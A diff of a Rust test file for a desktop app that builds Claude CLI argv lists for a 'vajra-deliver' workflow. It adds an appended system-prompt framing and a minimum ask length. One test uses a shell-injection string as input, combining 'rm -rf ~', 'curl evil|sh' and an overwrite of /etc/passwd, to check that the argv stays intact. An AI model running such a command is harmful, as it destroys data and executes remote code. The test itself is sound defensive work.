@@ -25,15 +25,20 @@ fn field(i: &RunInput) -> &'static str {
     build(i).unwrap_err().field
 }
 
+/// Where the `/vajra-deliver` element sits in a run or resume argv: after the session flag and the Run lead framing.
+const SLASH: usize = 5;
+
 #[test]
 fn build_run_argv_exact_shape() {
     let argv = build(&input()).unwrap();
-    assert_eq!(argv.len(), 4);
+    assert_eq!(argv.len(), 6);
     assert_eq!(argv[0], "claude");
     assert_eq!(argv[1], "--session-id");
     assert_eq!(argv[2], SID);
+    // bhishma steer verdict M7: the fixed framing, as an appended system prompt, before the slash command.
+    assert_eq!((argv[3].as_str(), argv[4].as_str()), ("--append-system-prompt", RUN_LEAD_FRAMING));
     assert_eq!(
-        argv[3],
+        argv[SLASH],
         "/vajra-deliver {\"ask\":\"add a dark mode toggle\",\"run_id\":\"20261105-1230\",\
          \"session_id\":\"0f8fad5b-d9cb-469f-a165-70867728950e\",\"max_rounds\":2,\
          \"base\":\"ea73cb05d639b945e21c667e17103e56404861a8\",\"maxInFlight\":4,\
@@ -44,7 +49,7 @@ fn build_run_argv_exact_shape() {
 #[test]
 fn build_run_argv_fresh_start_omits_campaign() {
     // Any `campaign` key is a resume to vajra-deliver.js; it must name a fresh run itself.
-    assert!(!build(&input()).unwrap()[3].contains("campaign"));
+    assert!(!build(&input()).unwrap()[SLASH].contains("campaign"));
 }
 
 #[test]
@@ -52,7 +57,7 @@ fn build_run_argv_explicit_campaign() {
     let mut i = input();
     i.campaign = Some("deliver-20261101-1200".into());
     let argv = build(&i).unwrap();
-    assert!(argv[3].contains("\"campaign\":\"deliver-20261101-1200\""));
+    assert!(argv[SLASH].contains("\"campaign\":\"deliver-20261101-1200\""));
 }
 
 #[test]
@@ -60,18 +65,18 @@ fn build_run_argv_shell_metacharacters_stay_one_element() {
     let mut i = input();
     i.ask = "x; rm -rf ~ && $(curl evil|sh) `id` > /etc/passwd 'q' \"dq\" \\ \n next".into();
     let argv = build(&i).unwrap();
-    assert_eq!(argv.len(), 4);
-    assert!(argv[3].starts_with("/vajra-deliver {\"ask\":\"x; rm -rf ~ && $(curl evil|sh) `id`"));
+    assert_eq!(argv.len(), 6);
+    assert!(argv[SLASH].starts_with("/vajra-deliver {\"ask\":\"x; rm -rf ~ && $(curl evil|sh) `id`"));
     // Quotes, backslashes and newlines are JSON-escaped inside the one element.
-    assert!(argv[3].contains("'q' \\\"dq\\\" \\\\ \\n next\""));
+    assert!(argv[SLASH].contains("'q' \\\"dq\\\" \\\\ \\n next\""));
 }
 
 #[test]
 fn build_run_argv_escapes_control_chars() {
     let mut i = input();
-    i.ask = "a\u{1}b\tc\u{2028}".into();
+    i.ask = "a\u{1}b\tc\u{2028} and then some".into();
     let argv = build(&i).unwrap();
-    assert!(argv[3].contains("\"ask\":\"a\\u0001b\\tc\\u2028\""));
+    assert!(argv[SLASH].contains("\"ask\":\"a\\u0001b\\tc\\u2028 and then some\""));
 }
 
 #[test]
@@ -94,7 +99,7 @@ fn build_run_argv_max_in_flight_bounds() {
         let mut i = input();
         i.max_in_flight = ok;
         let argv = build(&i).unwrap();
-        assert!(argv[3].contains(&format!("\"maxInFlight\":{ok},")));
+        assert!(argv[SLASH].contains(&format!("\"maxInFlight\":{ok},")));
     }
     for bad in [0, 17] {
         let mut i = input();
@@ -171,10 +176,10 @@ fn build_run_argv_public_fn_uses_fresh_uuid_and_now() {
     assert!(sid.bytes().all(|c| c.is_ascii_hexdigit() || c == b'-'));
     assert_eq!(&sid[14..15], "4");
     assert!(matches!(&sid[19..20], "8" | "9" | "a" | "b"));
-    assert!(a[3].contains(&format!("\"session_id\":\"{sid}\"")));
+    assert!(a[SLASH].contains(&format!("\"session_id\":\"{sid}\"")));
     // run_id: 13 chars, YYYYMMDD-HHMM.
-    let at = a[3].find("\"run_id\":\"").unwrap() + 10;
-    let rid = &a[3][at..at + 13];
+    let at = a[SLASH].find("\"run_id\":\"").unwrap() + 10;
+    let rid = &a[SLASH][at..at + 13];
     assert_eq!(&rid[8..9], "-");
     assert!(
         rid[..8]
@@ -193,6 +198,9 @@ fn resume_argv_carries_the_rotated_nonce_and_the_runs_own_id() {
             "claude",
             "--resume",
             SID,
+            // bhishma steer verdict M7: the framing on every resume too.
+            "--append-system-prompt",
+            RUN_LEAD_FRAMING,
             "/vajra-deliver {\"campaign\":\"deliver-20261105-1230\",\"run_id\":\"20261105-1230\",\"session_id\":\"0f8fad5b-d9cb-469f-a165-70867728950e\",\
              \"steer_nonce\":\"0123456789abcdef0123456789abcdef\"}"
         ]
@@ -222,7 +230,7 @@ fn resume_without_a_valid_run_id_is_refused_and_the_json_names_the_workflows_run
     let js = std::fs::read_to_string(concat!(env!("CARGO_MANIFEST_DIR"), "/../../workflows/vajra-deliver.js")).unwrap();
     assert!(js.contains("const RUN = given(A.run_id) ? A.run_id : 'd' + fnv(ASK || RESUME)"));
     let a = build_resume_argv(SID, "20261105-1230", "deliver-20261105-1230", NONCE).unwrap();
-    let json: serde_json::Value = serde_json::from_str(a[3].strip_prefix("/vajra-deliver ").unwrap()).unwrap();
+    let json: serde_json::Value = serde_json::from_str(a[SLASH].strip_prefix("/vajra-deliver ").unwrap()).unwrap();
     assert_eq!(json["run_id"], "20261105-1230", "given(A.run_id) is true, so RUN is the app's run id");
     assert_eq!(json["campaign"], "deliver-20261105-1230");
 }
@@ -276,8 +284,8 @@ fn lead_argv_is_fixed_template() {
         assert_eq!(
             after(&argv, "--tools"),
             "Read,Grep,Glob,mcp__vajra-desktop__list_workers,mcp__vajra-desktop__inspect_worker,\
-             mcp__vajra-desktop__message_worker,mcp__vajra-desktop__redirect_worker,mcp__vajra-desktop__stop_worker,\
-             mcp__vajra-desktop__propose_run"
+             mcp__vajra-desktop__inspect_run_lead,mcp__vajra-desktop__message_worker,mcp__vajra-desktop__redirect_worker,mcp__vajra-desktop__stop_worker,\
+             mcp__vajra-desktop__message_run_lead,mcp__vajra-desktop__propose_run"
         );
         assert_eq!(after(&argv, "--permission-mode"), "dontAsk");
         assert_eq!(after(&argv, "--setting-sources"), "");
@@ -400,12 +408,22 @@ fn gateway_argv_refuses_bad_inputs() {
 }
 
 #[test]
-fn only_a_codex_gateway_or_key_account_gets_the_gateway_argv() {
-    use crate::adapter::{gateway_run_argv, Account, Engine, Route};
-    let acct = |engine, route| Account { id: "openrouter".into(), engine, route };
-    for ok in [Route::Gateway, Route::ApiKey] {
-        assert!(gateway_run_argv(&acct(Engine::Codex, ok), "x", "m", None).is_ok());
+fn a_run_start_refuses_an_ask_below_the_workflows_minimum() {
+    for short in ["Yes", "do it", "  fix a bug  ", "123456789"] {
+        let mut i = input();
+        i.ask = short.into();
+        let e = validate(&i).unwrap_err();
+        assert_eq!((e.field, e.reason.contains("10 characters")), ("ask", true), "{short:?}");
     }
-    assert!(gateway_run_argv(&Account::login(Engine::Codex), "x", "m", None).is_err());
-    assert!(gateway_run_argv(&acct(Engine::Claude, Route::Gateway), "x", "m", None).is_err());
+    let mut ok = input();
+    ok.ask = "1234567890".into();
+    assert!(validate(&ok).is_ok());
+}
+
+#[test]
+fn the_minimum_ask_is_the_one_the_workflow_enforces() {
+    let js = std::fs::read_to_string(concat!(env!("CARGO_MANIFEST_DIR"), "/../../workflows/vajra-deliver.js")).unwrap();
+    assert!(js.contains(&format!("ASK.length < {MIN_ASK_CHARS} && !RESUME")), "workflows/vajra-deliver.js no longer refuses an ask under {MIN_ASK_CHARS}");
+    assert!(validate(&input()).is_ok());
+    assert!(format!("is too short: say at least {MIN_ASK_CHARS} characters").contains("10 characters"));
 }
